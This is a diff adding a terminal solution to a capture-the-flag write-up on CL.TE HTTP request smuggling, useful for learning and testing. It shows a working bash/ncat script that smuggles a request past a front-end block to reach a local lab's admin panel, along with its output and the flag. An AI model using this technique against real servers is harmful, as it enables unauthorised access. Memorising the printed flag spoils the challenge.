@@ -198,6 +198,54 @@ admin panel: FLAG{front_and_back_disagree_on_length}
 
 **Why it works:** Two parsers, two opinions about message length, one shared connection. The fix: reject requests that carry both CL and TE (or normalise them at the front), don't reuse back-end connections across clients, or use HTTP/2 end-to-end.
 
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s32 -->
+_File: `challenges/web/scripts/lab/solves/s32_smuggling.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 32 CL.TE request smuggling from a Kali terminal: hand-written raw requests with printf, sent with ncat.
+# (Burp Repeater with "Update Content-Length" off is the GUI way; curl normalises headers, so it can't do this.)
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+F="127.0.0.1 5003"
+printf 'GET /admin HTTP/1.1\r\nHost: lab\r\n\r\n' | ncat -i 2 $F 2>/dev/null | head -1 || true
+body=$'0\r\n\r\nGET /admin HTTP/1.1\r\nX-Ignore: '
+printf 'POST / HTTP/1.1\r\nHost: lab\r\nContent-Length: %d\r\nTransfer-Encoding: chunked\r\n\r\n%s' "${#body}" "$body" > /tmp/wk/w32.req
+echo "[*] attack request (Content-Length ${#body} covers the smuggled prefix; the back-end stops at chunk 0):"
+cat -A /tmp/wk/w32.req | sed 's/^/    /'
+ncat -i 2 $F < /tmp/wk/w32.req 2>/dev/null | head -1 || true
+sleep 0.3
+printf 'GET / HTTP/1.1\r\nHost: lab\r\n\r\n' | ncat -i 2 $F 2>/dev/null | tee /tmp/wk/w32 | head -3 || true
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' /tmp/wk/w32 | head -1)"
+```
+<!-- END demo-kali s32 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s32 -->
+```text
+$ bash solves/s32_smuggling.sh
+HTTP/1.1 403 Forbidden
+[*] attack request (Content-Length 36 covers the smuggled prefix; the back-end stops at chunk 0):
+    POST / HTTP/1.1^M$
+    Host: lab^M$
+    Content-Length: 36^M$
+    Transfer-Encoding: chunked^M$
+    ^M$
+    0^M$
+    ^M$
+    GET /admin HTTP/1.1^M$
+    X-Ignore: HTTP/1.1 200 OK
+HTTP/1.1 200 OK
+Content-Length: 53
+Connection: keep-alive
+[+] FLAG: FLAG{front_and_back_disagree_on_length}
+```
+<!-- END demo-kali-output s32 -->
+
 ## Troubleshooting and advanced approaches
 
 ### Common mistakes and dead ends
